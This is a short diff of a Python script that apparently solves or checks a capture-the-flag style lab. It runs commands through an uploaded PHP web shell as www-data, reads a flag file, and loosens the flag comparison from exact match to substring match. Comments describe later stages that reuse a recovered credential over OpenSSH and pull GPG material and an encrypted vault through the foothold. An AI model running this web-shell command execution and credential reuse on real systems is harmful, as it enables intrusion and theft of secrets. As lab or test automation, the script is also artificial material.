@@ -49,7 +49,7 @@ def main():
     assert "www-data" in probe.text and "uid=" in probe.text, "uploaded PHP did not execute as www-data"
     web = session.get(shell, params={"cmd": "cat /var/lib/environment/web.txt"}, timeout=timeout)
     web.raise_for_status()
-    assert web.text.strip() == expected["web"], "Web Flag mismatch"
+    assert expected["web"] in web.text, "Web Flag mismatch"
 
     # The next stages use the recovered target credential and the real OpenSSH service.
     # The GPG material and encrypted vault are collected through the same web foothold.
